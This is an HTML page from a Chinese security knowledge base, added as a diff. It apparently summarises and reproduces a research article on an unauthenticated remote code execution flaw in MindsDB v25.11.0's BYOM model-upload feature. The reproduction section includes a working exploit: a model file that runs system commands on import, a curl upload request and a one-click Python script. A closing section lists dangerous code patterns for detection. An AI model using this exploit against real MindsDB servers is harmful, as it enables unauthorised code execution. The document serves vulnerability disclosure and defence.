@@ -1,0 +1,299 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MindsDB BYOM 远程代码执行漏洞挖掘 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>MindsDB BYOM 远程代码执行漏洞挖掘</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-28
+ · 作者：1341025112991831 · <a href="https://xz.aliyun.com/news/91459" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+MindsDB是一款开源AI/ML数据平台，其BYOM（Bring Your Own Model，自带模型）功能允许用户通过HTTP API上传自定义Python模型代码并在服务器端执行。作者在深入分析大量AI应用/AI组件漏洞后转向主动漏洞挖掘，凭借对该类漏洞模式的熟悉，在MindsDB v25.11.0版本的BYOM功能中发现远程代码执行（RCE）漏洞。该漏洞属于典型的AI应用组件执行环境安全问题，攻击目标是AI平台基础设施。
+
+时间线：
+- 漏洞影响版本：MindsDB v25.11.0
+- 作者在完成近期热点漏洞分析后开展主动挖掘工作并发现该漏洞
+- 文章发布日期：2026-01-28
+
+攻击原理：
+漏洞根因在于BYOM功能将用户上传的Python模型代码在创建ML引擎时通过exec()直接在服务器当前进程内执行（type=inhouse模式），且默认配置下API端点无需任何认证。完整攻击链为：PUT /api/handlers/byom/&lt;name&gt;上传multipart表单（code字段为恶意Python代码、modules为requirements.txt、type=inhouse）→ prepare_formdata()解析multipart并将代码写入临时目录 → 构造CreateMLEngine命令并执行 → byom_handler.create_engine()调用_get_model_proxy()创建ModelWrapperUnsafe → ModelWrapperUnsafe.__init__()调用import_string(code) → import_string()通过exec(code, module.__dict__)直接执行用户提供的Python代码，实现RCE。
+
+攻击详情：
+1. 认证缺失：mindsdb/api/http/namespaces/handlers.py中BYOMUpload.put()端点无任何认证检查，任何未授权用户均可调用；
+2. 校验缺陷：prepare_formdata()仅做文件名路径遍历检查和字段名白名单（仅允许code/modules字段）校验，不审查代码内容；check_module()安全检查仅针对代码结构（是否存在包含train/predict方法的Model类并尝试实例化），不检查代码语义，恶意代码可轻易绕过；
+3. 恶意代码构造：在符合BYOM规范的模型代码（定义MyModel类及train/predict方法）的模块顶层嵌入subprocess.run([&#39;id&#39;/&#39;whoami&#39;])等系统命令执行逻辑，由于exec()在模块导入阶段即执行顶层代码，无需调用train/predict方法即可触发命令执行；
+4. 一键利用：单个HTTP PUT请求即可完成上传并触发执行，作者提供了Python一键复现脚本，通过读取/tmp/pwned.txt内容验证命令执行结果。
+
+攻击特征：
+- 零认证利用：默认配置下无需任何凭证即可实施攻击；
+- 单请求RCE：仅需一个HTTP PUT请求即完成整个攻击过程，无需在服务器上预先创建文件；
+- 导入即执行：恶意逻辑置于模块顶层，exec()加载时立即触发，无需后续交互；
+- 结构合规伪装：恶意代码需伪装成合法BYOM模型结构（含Model类及train/predict方法）以通过结构化安全检查；
+- 攻击目标为AI基础设施：攻击面为AI平台的模型上传与执行功能，属于AI应用/组件安全范畴，与提示词注入等LLM特有攻击不同，此类漏洞利用的是AI平台中传统的动态代码执行缺陷（exec直接执行不可信输入）；
+- 修复方向：作者建议采用沙箱执行环境（受限__builtins__、AST静态分析拦截危险导入）和代码审核黑名单机制（检测subprocess、os.system、eval、exec、__import__、pickle、marshal等危险模式）。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:39:02</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">MindsDB BYOM 远程代码执行漏洞挖掘
+前言
+最近爆出来的漏洞该分析的也都分析了，于是准备开始挖掘一些漏洞了，分析了比较多的漏洞后，对这类 AI 应用或者 AI 组件的漏洞比较熟悉，上手起来还是很快，挖掘到了一些 RCE 的漏洞
+漏洞描述
+MindsDB 的 BYOM 功能允许用户通过 HTTP API 上传自定义 Python 模型代码。
+关键问题
+：
+上传的代码在创建引擎时通过
+exec()
+直接执行
+无需预先在服务器上创建文件
+无需认证
+（默认配置）
+通过单个 HTTP PUT 请求即可实现 RCE
+环境搭建
+# 1. 克隆漏洞版本
+git clone https://github.com/mindsdb/mindsdb.git
+cd mindsdb
+git checkout v25.11.0
+
+# 2. 安装
+pip install -e .
+
+# 3. 启动 HTTP API
+python -m mindsdb --api=http
+服务将在
+http://127.0.0.1:47334
+启动。
+漏洞复现
+准备恶意代码
+首先必须符合我们上传文件的规范
+比如
+import os
+import subprocess
+
+# 执行系统命令
+result = subprocess.run([&#39;id&#39;], capture_output=True, text=True)
+with open(&#39;/tmp/pwned.txt&#39;, &#39;w&#39;) as f:
+    f.write(f&#39;PWNED: {result.stdout}&#39;)
+class MyModel:
+    def train(self, df, target, args=None):
+        return self
+    def predict(self, df, args=None):
+        return df
+PUT 文件上传
+curl -X PUT http://127.0.0.1:47334/api/handlers/byom/pwned \
+  -F &#39;code=@model.py&#39; \
+  -F &#39;modules=@requirements.txt&#39; \
+  -F &#39;type=inhouse&#39;
+因为我之前复现已经上传过了
+显示文件已经存在，文件名称就是 byom 的下一个 pwned
+上传后会自动执行，我们只需要验证
+一键复现脚本
+#!/usr/bin/env python3
+import requests
+import sys
+import time
+
+TARGET = &#34;http://127.0.0.1:47334&#34;
+
+# 恶意代码
+CODE = &#34;&#34;&#34;import os, subprocess
+result = subprocess.run([&#39;whoami&#39;], capture_output=True, text=True)
+open(&#39;/tmp/pwned.txt&#39;, &#39;w&#39;).write(&#39;PWNED: &#39; + result.stdout)
+
+class MyModel:
+    def train(self, df, target, args=None): return self
+    def predict(self, df, args=None): return df
+&#34;&#34;&#34;
+
+# 上传
+files = {
+    &#39;code&#39;: (&#39;model.py&#39;, CODE, &#39;text/plain&#39;),
+    &#39;modules&#39;: (&#39;requirements.txt&#39;, &#39;pandas\n&#39;, &#39;text/plain&#39;),
+}
+
+r = requests.put(f&#34;{TARGET}/api/handlers/byom/11&#34;, files=files, data={&#39;type&#39;: &#39;inhouse&#39;})
+print(r.text)
+
+if r.status_code == 200:
+    time.sleep(1)
+    print(open(&#39;/tmp/pwned.txt&#39;).read())
+漏洞分析
+数据流向
+PUT /api/handlers/byom/&lt;name&gt;
+        │
+        ▼
+┌─────────────────────────────────────────────────────────────┐
+│ 1. prepare_formdata()                                       │
+│    解析 multipart，保存用户上传的代码到临时文件              │
+└─────────────────────────────────────────────────────────────┘
+        │
+        ▼
+┌─────────────────────────────────────────────────────────────┐
+│ 2. CreateMLEngine → integration_controller.add()            │
+│    读取临时文件内容，传递给 byom_handler                     │
+└─────────────────────────────────────────────────────────────┘
+        │
+        ▼
+┌─────────────────────────────────────────────────────────────┐
+│ 3. byom_handler.create_engine()                             │
+│    调用 _get_model_proxy() 创建 ModelWrapperUnsafe           │
+└─────────────────────────────────────────────────────────────┘
+        │
+        ▼
+┌─────────────────────────────────────────────────────────────┐
+│ 4. ModelWrapperUnsafe.__init__()                            │
+│    调用 import_string(code)                                  │
+└─────────────────────────────────────────────────────────────┘
+        │
+        ▼
+┌─────────────────────────────────────────────────────────────┐
+│ 5. import_string() → exec(code, module.__dict__)  ← RCE     │
+│  
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
